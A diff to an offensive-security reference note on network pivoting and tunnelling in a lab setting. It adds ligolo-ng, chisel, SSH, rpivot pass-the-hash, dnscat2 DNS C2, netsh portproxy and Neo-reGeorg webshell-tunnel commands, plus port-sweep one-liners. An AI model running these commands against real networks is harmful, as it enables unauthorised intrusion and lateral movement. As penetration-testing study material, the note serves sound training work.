@@ -12,17 +12,17 @@ Use a compromised host (pivot/beachhead) to relay traffic into internal network 
 
 | Tool | Purpose |
 |---|---|
-| [[Tools/Remote Access/ligolo-ng\|Ligolo-ng]] | TUN agent tunnel — transparent routing, no proxychains needed (preferred) |
-| [[Tools/Remote Access/Chisel\|Chisel]] | TCP/UDP tunnel over HTTP — SOCKS5 support |
+| [[Tools/Remote Access/ligolo-ng\|Ligolo-ng]] | TUN agent tunnel — transparent routing, no proxychains needed (preferred). Kali: `sudo apt install ligolo-ng ligolo-ng-common-binaries` |
+| [[Tools/Remote Access/Chisel\|Chisel]] | TCP/UDP tunnel over HTTP — SOCKS5 (incl. UDP via `udpsocks`). Kali: `chisel` + `chisel-common-binaries` |
 | `ssh` | Native port forwarding (`-L`, `-R`, `-D`) + dynamic SOCKS proxy (standard binary) |
 | [[Tools/Remote Access/Proxychains\|proxychains]] | Route any tool through a SOCKS/HTTP proxy |
 | [[Tools/Payloads & Shells/metasploit\|Metasploit]] | `route`/autoroute, `socks_proxy`, `portfwd` modules |
 | [[Tools/Remote Access/sshuttle\|sshuttle]] | VPN-over-SSH — routes entire subnet transparently |
 | [[Tools/Remote Access/socat\|socat]] | Port relay and forwarding (incl. UDP) |
 | [[Tools/Remote Access/dnscat2\|dnscat2]] | DNS-tunneled C2 + covert pivoting |
-| [[Tools/Remote Access/reGeorg\|reGeorg]] | SOCKS proxy over HTTP via an uploaded webshell — when no direct egress |
+| [[Tools/Remote Access/reGeorg\|reGeorg]] / [Neo-reGeorg](https://github.com/L-codes/Neo-reGeorg) | SOCKS proxy over HTTP via an uploaded webshell — when no direct egress (Neo = maintained, keyed, py3) |
 | [[Tools/Network/netsh\|netsh]] | Windows built-in `portproxy` port forwarding |
-| [rpivot](https://github.com/klsecservices/rpivot) | Reverse SOCKS proxy for restricted egress (legacy, Python 2) |
+| [rpivot](https://github.com/klsecservices/rpivot) | Reverse SOCKS proxy that can authenticate through a corporate **NTLM proxy** (legacy, Python 2) |
 | [ptunnel-ng](https://github.com/utoni/ptunnel-ng) | TCP-over-ICMP tunnel — when only ping egress is allowed |
 
 ---
@@ -80,15 +80,31 @@ arp -a
 # Linux bash
 for i in {1..254}; do (ping -c 1 172.16.5.$i | grep "bytes from" &); done
 
-# Windows CMD
+# Windows CMD (inside a .bat file double the percent signs: %%i)
 for /L %i in (1,1,254) do ping 172.16.5.%i -n 1 -w 100 | find "Reply"
 
-# Windows PowerShell
+# Windows PowerShell (5.1 and 7)
 1..254 | % {"172.16.5.$($_): $(Test-Connection -Count 1 -ComputerName 172.16.5.$($_) -Quiet)"}
 
 # Metasploit
 run post/multi/gather/ping_sweep RHOSTS=172.16.5.0/23
 ```
+
+### TCP sweeps (when ICMP is dropped)
+
+Windows Defender Firewall drops inbound echo by default, so a ping sweep under-counts Windows hosts. Knock on a port every Windows box answers (445, 135, 3389) or every Linux box answers (22) instead — from the pivot, with nothing uploaded:
+
+```bash
+# Linux pivot — bash /dev/tcp, 1 s timeout per probe, parallel
+for i in {1..254}; do for p in 22 445 3389; do (timeout 1 bash -c "echo >/dev/tcp/172.16.5.$i/$p" 2>/dev/null && echo "172.16.5.$i:$p open" &); done; done; wait
+```
+```powershell
+# Windows pivot — TcpClient with a 300 ms timeout (Test-NetConnection is far too slow for a sweep)
+foreach ($i in 1..254) { foreach ($p in 445,3389) { $c = New-Object Net.Sockets.TcpClient
+  if ($c.ConnectAsync("172.16.5.$i",$p).Wait(300) -and $c.Connected) { "172.16.5.$i`:$p open" }; $c.Dispose() } }
+# PowerShell 7 only: Test-Connection 172.16.5.10 -TcpPort 445 -TimeoutSeconds 1
+```
+Both lab-verified against a local listener. Once a tunnel is up you can scan from Kali instead — with ligolo-ng `nmap -sn`/ICMP works directly; through SOCKS it's `-sT -Pn` only.
 
 ---
 
@@ -156,6 +172,11 @@ ssh -R <pivotIP>:9090:0.0.0.0:9050 ubuntu@<pivotIP> -vN
 # Safe default — bind the pivot's LOOPBACK (always allowed), then use it from on-box
 ssh -R 9090:0.0.0.0:9050 ubuntu@<pivotIP> -vN
 ```
+The `0.0.0.0` in the *destination* half means "connect to this box" — Linux treats a connect to 0.0.0.0 as localhost. `127.0.0.1:9050` is the clearer spelling and doesn't depend on that OS quirk.
+
+> [!tip] **Tunnel-only SSH sessions:** `-N` (no remote command) + `-f` (background after auth) + `-o ExitOnForwardFailure=yes` (exit instead of silently running without the forward if the port is taken — the default is `no`). E.g. `ssh -fN -o ExitOnForwardFailure=yes -D 9050 user@pivot`.
+
+> [!tip] **Add a forward to an SSH session you already have.** Type `Enter` `~C` then `-D 9050` (or `-L …`/`-R …`) at the ssh prompt. Since **OpenSSH 9.2 the `~C` command line is off by default** (`EnableEscapeCommandline no` — confirmed in Kali's OpenSSH 10.6 `ssh -G`), so start the session with `-o EnableEscapeCommandline=yes` if you expect to need it.
 
 > [!warning] **A bind address on `-R` is ignored unless the pivot's sshd allows it.** `man 5 sshd_config`: *"By default, sshd binds remote port forwardings to the loopback address"* and **`GatewayPorts` defaults to `no`**. So `-R <pivotIP>:9090:...` quietly gives you `127.0.0.1:9090` **on the pivot** — other internal hosts can't reach it, and you get no error. To expose it network-wide the pivot needs `GatewayPorts yes` (bind wildcard) or `clientspecified` (honour your address) in `/etc/ssh/sshd_config` + an sshd reload — a config change on a target, so prefer the loopback form, or relay it onward with socat/netsh instead.
 
@@ -198,25 +219,27 @@ Key settings:
 
 ```bash
 # At the bottom — set your proxy
-socks4  127.0.0.1 9050    # for SSH -D or Metasploit socks4a
-socks5  127.0.0.1 1080    # for ligolo-ng, chisel, SOCKS5 proxies
+socks4  127.0.0.1 9050    # Kali's default line — SSH -D speaks SOCKS4 and 5; Metasploit socks4a
+socks5  127.0.0.1 1080    # chisel R:socks, Neo-reGeorg, other SOCKS5 proxies
+# (ligolo-ng is NOT a SOCKS proxy — it's a TUN route; no proxychains entry needed)
 
-# Optional — disable DNS leak protection if causing issues
-# proxy_dns
+# proxy_dns (on by default) resolves names through the proxy — comment it out only if
+# hostname lookups break and you're targeting by IP anyway
+proxy_dns
 ```
 
 ```bash
-# Verify tunnel is working
-curl --socks5 127.0.0.1:1080 http://172.16.5.19
+# Verify tunnel is working — --socks5-hostname resolves names at the far end (plain --socks5 resolves locally)
+curl --socks5-hostname 127.0.0.1:1080 http://172.16.5.19
 
-# Then use normally
-proxychains nmap -sT -Pn -p22,80,443,3389 172.16.5.19
-proxychains crackmapexec smb 172.16.5.0/24
+# Then use normally (-q silences the per-connection [proxychains] chatter)
+proxychains -q nmap -sT -Pn -n -p22,80,443,3389 172.16.5.19
+proxychains -q nxc smb 172.16.5.0/24        # NetExec — Kali's replacement for crackmapexec
 proxychains xfreerdp /v:172.16.5.19 /u:victor /p:pass@123
 proxychains firefox-esr http://172.16.5.135:80
 ```
 
-> ProxyChains can be slow. Use `-sT` (TCP connect) with nmap — SYN scan doesn't work through proxies.
+> ProxyChains can be slow. Use `-sT` (TCP connect) with nmap — SYN scan, UDP scan, ping and OS detection don't work through SOCKS. Add `-n` (no reverse DNS) and trim the port list; a full `-p-` through SOCKS takes hours. Keep several proxy setups side-by-side with `proxychains -f ~/pc-pivot2.conf …`.
 
 ---
 
@@ -245,23 +268,27 @@ scp chisel user@10.129.202.64:~/
 
 ```bash
 # Pivot host — run chisel server
-./chisel server -v -p 1234 --socks5
+./chisel server -v -p 9001 --socks5
 
 # Attacker — connect and create SOCKS proxy on local port 1080
-./chisel client -v 10.129.202.64:1234 socks
+./chisel client -v 10.129.202.64:9001 socks
 # Edit /etc/proxychains.conf: socks5 127.0.0.1 1080
 ```
 
 ### Reverse SOCKS (attacker hosts the server — preferred when pivot can't receive inbound)
 
 ```bash
-# Attacker — run reverse server (--reverse is all R: remotes need)
-sudo ./chisel server --reverse -v -p 1234
+# Attacker — run reverse server (--reverse is all R: remotes need; no sudo for a high port)
+chisel server --reverse -v -p 9001 --auth tester:'S0meLongPass'
 
 # Pivot host — connect back to attacker
-./chisel client -v 10.10.14.17:1234 R:socks
+./chisel client -v --auth tester:'S0meLongPass' 10.10.14.17:9001 R:socks
 # Proxy on attacker at 127.0.0.1:1080
 ```
+
+> [!warning] **Lock the reverse server down.** Without `--auth`, anyone who can reach your chisel port can open `R:` listeners *on your box* or use your tunnel. `--auth user:pass` on both ends fixes that (a wrong password = `Authentication failed`, and the client keeps retrying — lab-verified). Pin the server key too: the server logs `Fingerprint …` at start-up; give the client `--fingerprint <that value>`.
+
+> [!warning] **`R:socks` binds `127.0.0.1:1080`, but other `R:` port forwards bind ALL interfaces** on your box (lab-verified with `ss`: `R:socks` → `127.0.0.1:1080`, `R:18154:…` → `*:18154`). On a shared VPN that publishes the internal service to everyone on it. Prefix the local interface: `R:127.0.0.1:8080:172.16.5.19:80`.
 
 > [!note] **`--socks5` is for *forward* SOCKS only** — it enables the *server's* own SOCKS endpoint, which a client reaches with a plain `socks` remote. For `R:socks` the exit node is the **client**, so `--reverse` alone is enough (tested both ways on chisel 1.12.1: identical result). Harmless to pass, but it misleads you about which side proxies.
 
@@ -269,15 +296,16 @@ sudo ./chisel server --reverse -v -p 1234
 
 ```bash
 # Forward attacker port 8080 → internal target 172.16.5.19:80
-./chisel client 10.129.202.64:1234 8080:172.16.5.19:80
+./chisel client 10.129.202.64:9001 8080:172.16.5.19:80
 
-# Reverse forward — internal target port accessible on attacker
-./chisel client 10.10.14.17:1234 R:8080:172.16.5.19:80
+# Reverse forward — internal target port accessible on attacker (loopback only)
+./chisel client 10.10.14.17:9001 R:127.0.0.1:8080:172.16.5.19:80
 
-# Expose the PIVOT'S OWN loopback service (remote-host defaults to the
-# server's 127.0.0.1) — the stable-SSH trick below in one remote
-./chisel client 10.10.14.17:1234 R:2222:127.0.0.1:22
+# Expose the PIVOT'S OWN loopback service — the stable-SSH trick below in one remote
+./chisel client 10.10.14.17:9001 R:127.0.0.1:2222:127.0.0.1:22
 ```
+
+**Getting the binary onto the pivot:** Kali's `chisel-common-binaries` package ships every build — `/usr/share/chisel-common-binaries/chisel_<ver>_{linux_amd64,darwin_arm64,windows_amd64.exe,…}` and `/usr/share/windows-resources/binaries/chisel_amd64.exe`. Serve that directory instead of fetching from GitHub. Keep the pivot's chisel on the **same version** as yours.
 
 ### Chisel carries UDP too
 
@@ -285,14 +313,19 @@ The remote spec takes a trailing `/<protocol>` (defaults to `tcp`), so chisel tu
 
 ```bash
 # Attacker's 15353/udp → internal DNS server 172.16.5.10:53
-./chisel client 10.129.202.64:1234 15353:172.16.5.10:53/udp
+./chisel client 10.129.202.64:9001 15353:172.16.5.10:53/udp
 dig -p 15353 @127.0.0.1 inlanefreight.local
 
 # Reverse direction works the same
-./chisel client 10.10.14.17:1234 R:1161:172.16.5.20:161/udp
+./chisel client 10.10.14.17:9001 R:127.0.0.1:1161:172.16.5.20:161/udp
 ```
 
-> [!warning] **UDP *through SOCKS* is a different feature and isn't in the shipped build.** Upstream master added `udpsocks` / `R:udpsocks` (SOCKS5 UDP ASSOCIATE), but Kali's **1.12.1** help lists only the `/udp` remote form above — so proxychains still can't carry UDP here. Check your build with `chisel client --help` before planning around it; otherwise relay UDP with [[#UDP Pivoting via Socat|socat]].
+**UDP through SOCKS (`udpsocks`) — chisel 1.13.0+, which Kali now ships.** `udpsocks` is a SOCKS5 proxy that also does **UDP ASSOCIATE**, so one listener carries TCP *and* UDP to any internal host:
+
+```bash
+./chisel client --auth tester:'S0meLongPass' 10.10.14.17:9001 R:11080:udpsocks    # pivot → attacker 127.0.0.1:11080 (TCP+UDP)
+```
+Lab-verified on 1.13.0: a raw SOCKS5 UDP ASSOCIATE through `R:11080:udpsocks` reached a UDP echo service and returned the reply. Both chisel ends must be ≥1.13. **proxychains still can't use it** (it hooks TCP `connect()` only) — you need a client that speaks UDP ASSOCIATE natively, so for `dig`/`snmpwalk` the fixed `/udp` remote above is simpler, or relay UDP with [[#UDP Pivoting via Socat|socat]].
 
 ---
 
@@ -360,7 +393,7 @@ flowchart TD
 
 Modern reverse tunneling tool. Creates a TUN interface on the attacker — routed traffic goes directly through the tunnel without proxychains (it builds a userland network stack with gVisor). Much faster than chisel + proxychains for scanning.
 
-Two binaries: `proxy` (runs on attacker) and `agent` (runs on pivot).
+Two binaries: `proxy` (runs on attacker) and `agent` (runs on pivot). On Kali, `sudo apt install ligolo-ng ligolo-ng-common-binaries` gives you `ligolo-proxy` / `ligolo-agent` on the PATH **plus every agent build** in `/usr/share/ligolo-ng-common-binaries/` (`ligolo-ng_agent_<ver>_{linux,darwin,windows}_{amd64,arm64}`) and `/usr/share/windows-resources/binaries/ligolo-ng_agent_amd64.exe` — no GitHub download needed. Below, `./proxy` = `ligolo-proxy`.
 
 > [!important] **v0.6+ does everything from the console — no manual `ip` commands.** Older guides (and the manual method below) use `ip tuntap`/`ip route`. On ligolo-ng ≥ v0.6 create the interface and routes *inside the proxy console* instead — cleaner, no root `ip` juggling, and routes persist to the config file:
 > ```text
@@ -399,6 +432,7 @@ curl -s $API | grep -o 'https://[^"]*agent_[0-9.]*_windows_amd64\.zip' | head -1
 
 ```bash
 sudo ./proxy -selfcert -laddr 0.0.0.0:11601
+# Writes ligolo-ng.yaml (interfaces/routes persist) into the CWD — start it from a per-engagement dir.
 ```
 
 ### Run agent on pivot host
@@ -410,6 +444,8 @@ sudo ./proxy -selfcert -laddr 0.0.0.0:11601
 # Windows pivot
 .\agent.exe -connect 10.10.14.x:11601 -ignore-cert
 ```
+
+`-ignore-cert` accepts *any* certificate — fine on a lab VPN, but on a client network pin it instead: run `certificate_fingerprint` in the proxy console and start the agent with `-accept-fingerprint <sha256>`. (Both confirmed in 0.9.2's command/flag lists.)
 
 ### In the proxy console (after agent connects)
 
@@ -476,10 +512,13 @@ Run a second agent on the internal host, connecting to the pivot's listener:
 ./agent -connect 172.16.5.19:11601 -ignore-cert
 ```
 
-Back in the proxy console — a new session appears. Select it, start it, add the new subnet route:
+Back in the proxy console — a new session appears. **Each tunnel needs its own TUN interface** — the first one is already bound to Pivot1's session — so create a second one for it:
 
-```bash
-sudo ip route add 172.16.6.0/24 dev ligolo
+```text
+ligolo-ng » interface_create --name ligolo2
+ligolo-ng » interface_add_route --name ligolo2 --route 172.16.6.0/24
+ligolo-ng » session                          # pick the new (deeper) agent
+[Agent2] » tunnel_start --tun ligolo2
 ```
 
 ---
@@ -506,10 +545,15 @@ set SESSION 1
 set SUBNET 172.16.5.0
 run
 
-# Or from meterpreter session directly
+# Or from msfconsole — the native command (same effect, no module)
+route add 172.16.5.0/23 1           # subnet → session 1
+route print
+
+# Legacy meterpreter script (prints a deprecation warning, still works)
 run autoroute -s 172.16.5.0/23
 run autoroute -p            # list active routes
 ```
+Routes only apply to Metasploit's own modules (scanners, exploits); to use external tools, add `auxiliary/server/socks_proxy` on top and point proxychains at it.
 
 ### Port forwarding from meterpreter
 
@@ -593,14 +637,18 @@ Python transparent proxy — creates iptables rules on attacker to route a subne
 ```bash
 sudo apt-get install sshuttle
 
-# Route 172.16.5.0/23 through SSH to pivot
-sudo sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 -v
+# Run as YOUR user — sshuttle calls sudo itself for the firewall rules. Prefixing sudo makes it
+# SSH as root, so your keys / ssh-agent / known_hosts aren't used.
+sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 -v
 
 # Multiple subnets
-sudo sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 10.10.10.0/24 -v
+sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 10.10.10.0/24 -v
 
 # Let sshuttle discover the pivot's own subnets, and forward DNS through the tunnel
-sudo sshuttle -r ubuntu@10.129.202.64 -N --dns -v
+sshuttle -r ubuntu@10.129.202.64 -N --dns -v
+
+# Key auth: pass ssh options through
+sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 --ssh-cmd 'ssh -i ./id_ed25519'
 ```
 
 | Flag | Use |
@@ -632,6 +680,15 @@ python2.7 client.py --server-ip 10.10.14.18 --server-port 9999
 proxychains firefox-esr 172.16.5.135:80
 ```
 
+**Why you'd still reach for it — corporate NTLM proxies.** If the pivot's only way out is an authenticating web proxy, rpivot's client authenticates to it (password or pass-the-hash):
+
+```bash
+python2.7 client.py --server-ip 10.10.14.18 --server-port 9999 \
+  --ntlm-proxy-ip 172.16.5.10 --ntlm-proxy-port 8080 --domain INLANEFREIGHT.LOCAL --username svc_web --password 'P@ss'
+# or --hashes LMHASH:NTHASH instead of --password
+```
+Kali no longer ships Python 2 — run the **server** side in a `python:2.7` container or use the pivot's own python2; the client must match whatever the pivot has. (chisel `--proxy` and ligolo's agent `-proxy` can ride a plain or Basic-auth HTTP/SOCKS proxy, but not NTLM.)
+
 ---
 
 ## Windows Pivoting Tools
@@ -639,24 +696,36 @@ proxychains firefox-esr 172.16.5.135:80
 ### Netsh portproxy (built-in)
 
 ```cmd
-# Pivot listens on 8080, forwards to internal host:3389
+:: Needs an ADMIN prompt, and the IP Helper service (iphlpsvc) running — portproxy is implemented by it
+sc query iphlpsvc
+
+:: Pivot listens on 8080, forwards to internal host:3389
 netsh.exe interface portproxy add v4tov4 listenport=8080 listenaddress=10.129.15.150 connectport=3389 connectaddress=172.16.5.25
 
-# Verify
+:: Windows Firewall still filters the listen port — open it, or the forward "works" but nothing connects
+netsh advfirewall firewall add rule name="pp8080" dir=in action=allow protocol=TCP localport=8080
+
+:: Verify
 netsh.exe interface portproxy show v4tov4
 
-# Connect from attacker via RDP through pivot
-xfreerdp /v:10.129.15.150:8080 /u:victor /p:pass@123
+:: Connect from attacker via RDP through pivot
+::   xfreerdp /v:10.129.15.150:8080 /u:victor /p:pass@123
 
-# Cleanup
+:: Cleanup — the rule and the proxy both persist across reboots
 netsh.exe interface portproxy delete v4tov4 listenport=8080 listenaddress=10.129.15.150
+netsh advfirewall firewall delete rule name="pp8080"
 ```
+portproxy is **TCP only** (no UDP), and `v4tov4` is the usual form; `v4tov6`/`v6tov4` exist for mixed stacks.
 
 ### Plink (Windows SSH client — PuTTY CLI)
 
 ```cmd
 plink -ssh -D 9050 ubuntu@10.129.15.50
+:: Non-interactive shell? plink hangs on the unknown-host-key prompt. Pre-accept it:
+plink -ssh -batch -hostkey SHA256:<fp> -N -D 9050 ubuntu@10.129.15.50
+:: (older plink: echo y | plink ...)
 ```
+Kali ships a Windows build at `/usr/share/windows-resources/binaries/plink.exe`.
 
 > [!tip] **Modern Windows has OpenSSH built in** (Windows 10 1809+ / Server 2019+) — `C:\Windows\System32\OpenSSH\ssh.exe`. So `ssh -D 9050`, `ssh -L`, and `ssh -R` often work on a Windows pivot with **no Plink needed**. Check with `where ssh` / `ssh -V`.
 
@@ -664,23 +733,12 @@ plink -ssh -D 9050 ubuntu@10.129.15.50
 
 Uses RDP Dynamic Virtual Channels to tunnel SOCKS through an existing RDP session.
 
-```bash
-1. RDP into pivot host:
-   xfreerdp /v:172.16.5.19 /u:victor /p:pass@123
-
-2. On pivot host — register plugin:
-   regsvr32.exe SocksOverRDP-Plugin.dll
-
-3. From pivot host — RDP into internal host (plugin activates automatically)
-
-4. On internal host — run server as admin:
-   SocksOverRDP-Server.exe
-
-5. Verify SOCKS listening on pivot (static port 1080):
-   netstat -antb | findstr 1080
-
-6. Configure Proxifier on pivot host → 127.0.0.1:1080
-```
+1. RDP into the pivot host: `xfreerdp /v:172.16.5.19 /u:victor /p:pass@123`
+2. On the pivot — register the client plugin (it loads into `mstsc.exe`): `regsvr32.exe SocksOverRDP-Plugin.dll`
+3. From the pivot, `mstsc` into the internal host — the plugin activates on connect.
+4. On the internal host — copy over and run the server as admin: `SocksOverRDP-Server.exe`
+5. Back on the pivot, confirm the SOCKS listener (fixed port 1080): `netstat -antb | findstr 1080`
+6. Point Proxifier (or any SOCKS-aware tool) on the pivot at `127.0.0.1:1080`.
 
 ---
 
@@ -697,7 +755,8 @@ A compromised Mac is a Unix pivot — most of this note works unchanged, with a 
 | Windows `netsh portproxy` | no equivalent; use `pf` rdr rules or just socat |
 
 ```bash
-# socat is the most portable relay on a Mac (brew install socat, or often already present)
+# socat is NOT shipped with macOS — brew install socat, or drop a static build.
+# Built-in fallbacks: ssh -L/-R/-D (native), or BSD nc (one connection, no fork)
 socat TCP4-LISTEN:8080,fork TCP4:172.16.5.19:8443
 ```
 
@@ -710,9 +769,9 @@ socat TCP4-LISTEN:8080,fork TCP4:172.16.5.19:8443
 Covert C2 channel over DNS. Bypasses firewalls that only allow DNS traffic.
 
 ```bash
-# Attacker — start server
-git clone https://github.com/iagox86/dnscat2.git
-sudo ruby dnscat2.rb --dns host=10.10.14.18,port=53,domain=inlanefreight.local --no-cache
+# Attacker — start server (Kali package: sudo apt install dnscat2-server → `dnscat2-server`)
+sudo dnscat2-server --dns host=10.10.14.18,port=53,domain=inlanefreight.local --no-cache
+# it prints a pre-shared secret — clients must supply it (or set your own with --secret=<value>)
 
 # Windows pivot — PowerShell client
 git clone https://github.com/lukebaggett/dnscat2-powershell.git
@@ -723,6 +782,14 @@ Start-Dnscat2 -DNSserver 10.10.14.18 -Domain inlanefreight.local -PreSharedSecre
 window -i 1
 ```
 
+**Pivoting through it — `listen` is dnscat2's `ssh -L`.** Inside a session window:
+
+```text
+listen 127.0.0.1:2222 172.16.5.19:22     # attacker 127.0.0.1:2222 → (via DNS) → 172.16.5.19:22
+listen 3389 172.16.5.25:3389             # local host defaults to 0.0.0.0 — prefer the 127.0.0.1 form
+```
+Then `ssh -p 2222 user@127.0.0.1`. Expect single-digit KB/s — fine for SSH/RDP control, not for bulk transfer.
+
 ---
 
 ## ICMP Tunneling (ptunnel-ng)
@@ -730,7 +797,8 @@ window -i 1
 Encapsulates TCP inside ICMP echo packets. Bypasses firewalls that block all TCP/UDP but allow ping.
 
 ```bash
-# Transfer to pivot host
+# Kali: sudo apt install ptunnel-ng (the installed-by-default `ptunnel` is the old, incompatible original)
+# Transfer to pivot host (build statically if the pivot's libc differs)
 scp -r ptunnel-ng ubuntu@10.129.202.64:~/
 
 # Pivot host — start server
@@ -842,6 +910,19 @@ proxychains nmap -sT -Pn -p22,445,3389 172.16.5.19
 
 > [!note] reGeorg tunnels TCP over HTTP POST requests. It's slow but works when only port 80/443 egress is allowed. Requires a web shell upload vector (file upload vuln, LFI write, CMS plugin upload, etc.).
 
+### Neo-reGeorg (maintained successor)
+
+The original is unmaintained Python 2 and its tunnel file is unauthenticated — anyone who finds `tunnel.php` gets your proxy. [Neo-reGeorg](https://github.com/L-codes/Neo-reGeorg) keys the tunnel and runs on Python 3:
+
+```bash
+git clone https://github.com/L-codes/Neo-reGeorg.git && cd Neo-reGeorg
+python3 neoreg.py generate -k 'S0meLongKey'          # → neoreg_servers/tunnel.{php,aspx,ashx,jsp,jspx,go}
+# upload the matching tunnel.* to the target web root, then:
+python3 neoreg.py -k 'S0meLongKey' -u http://target.com/uploads/tunnel.php -p 1080    # SOCKS5 on 127.0.0.1:1080
+proxychains -q nmap -sT -Pn -p22,445,3389 172.16.5.19
+```
+Remove the tunnel file when you're done — it's an access path you've added to the client's web server; record it in your artefact log.
+
 ---
 
 ## Multi-Hop Proxychains
@@ -893,7 +974,10 @@ Beyond the CPTS toolkit above, these come up constantly in real engagements — 
 | Quick SOCKS proxy, Linux pivot | `ssh -D` + proxychains |
 | Fast scanning through pivot | ligolo-ng (TUN interface, no proxychains) |
 | Reach the pivot's own 127.0.0.1 services | ligolo-ng route to `240.0.0.1/32` |
-| HTTP(S) traversal only, good OPSEC | chisel (reverse) |
+| HTTP(S) egress only, pivot can run a binary | chisel (reverse, `--auth`) |
+| HTTP only, you can upload to the web root but can't run a binary | Neo-reGeorg |
+| Only egress is an authenticating NTLM proxy | rpivot (`--ntlm-proxy-ip`); chisel's `--proxy http://user:pass@…` only covers Basic-auth proxies |
+| UDP services (DNS/SNMP) through the pivot | chisel `/udp` remote, chisel `udpsocks`, or ligolo-ng |
 | WebSocket-only egress / strict web proxy | wstunnel |
 | Windows pivot, no SSH | netsh, Plink, or chisel Windows binary (modern Win has built-in `ssh`) |
 | Multiple network hops | ligolo-ng (listener_add) or SSH -J |
@@ -912,7 +996,7 @@ INITIAL RECON FROM PIVOT
 [ ] ip a / ifconfig — find additional interfaces/subnets
 [ ] ip route / netstat -r — routing table
 [ ] arp -a — cached adjacent hosts
-[ ] Ping sweep internal subnet(s)
+[ ] Ping sweep internal subnet(s); TCP sweep 22/445/3389 if ICMP is dropped
 
 SSH TUNNELING
 [ ] ssh -D 9050 <pivot> → dynamic SOCKS, configure proxychains
@@ -921,26 +1005,28 @@ SSH TUNNELING
 [ ] ssh -J <pivot> <internal> → ProxyJump direct access
 
 LIGOLO-NG (preferred for scanning; v0.6+ console workflow)
-[ ] sudo ./proxy -selfcert -laddr 0.0.0.0:11601
-[ ] ./agent -connect <attacker>:11601 -ignore-cert   (or -bind on the agent if no egress)
+[ ] sudo apt install ligolo-ng ligolo-ng-common-binaries   (agents for every OS in /usr/share/ligolo-ng-common-binaries/)
+[ ] sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+[ ] ./agent -connect <attacker>:11601 -ignore-cert   (or -accept-fingerprint; -bind on the agent if no egress)
 [ ] interface_create --name ligolo
 [ ] interface_add_route --name ligolo --route <subnet>
 [ ] session  → pick agent → tunnel_start --tun ligolo
 [ ] Reach pivot's own localhost: interface_add_route --name ligolo --route 240.0.0.1/32
-[ ] For double pivot: listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601
+[ ] For double pivot: listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601, then a SECOND interface for the new session
 
 CHISEL
-[ ] Reverse: sudo ./chisel server --reverse -v -p 1234 --socks5 (attacker)
-[ ] ./chisel client <attacker>:1234 R:socks (pivot)
+[ ] Reverse: chisel server --reverse -v -p 9001 --auth user:pass (attacker)
+[ ] ./chisel client --auth user:pass <attacker>:9001 R:socks (pivot)
+[ ] R: port forwards bind all interfaces — use R:127.0.0.1:<port>:<host>:<port>
 [ ] Configure proxychains: socks5 127.0.0.1 1080
 
 METASPLOIT
 [ ] use auxiliary/server/socks_proxy → background SOCKS
-[ ] use post/multi/manage/autoroute → route subnet through session
+[ ] use post/multi/manage/autoroute  (or: route add <subnet> <session>) → route subnet through session
 [ ] portfwd add → single port forward from meterpreter
 
 WINDOWS PIVOT
-[ ] netsh portproxy → built-in, no extra tools
+[ ] netsh portproxy → built-in, admin + iphlpsvc + firewall rule; clean up both
 [ ] Plink → PuTTY SSH SOCKS proxy
 [ ] chisel Windows binary → same as Linux
 ```
@@ -948,5 +1034,5 @@ WINDOWS PIVOT
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-10-14*
-*Model: claude-opus-5*
+*Updated: 2026-12-21*
+*Model: claude-opus-5-5*
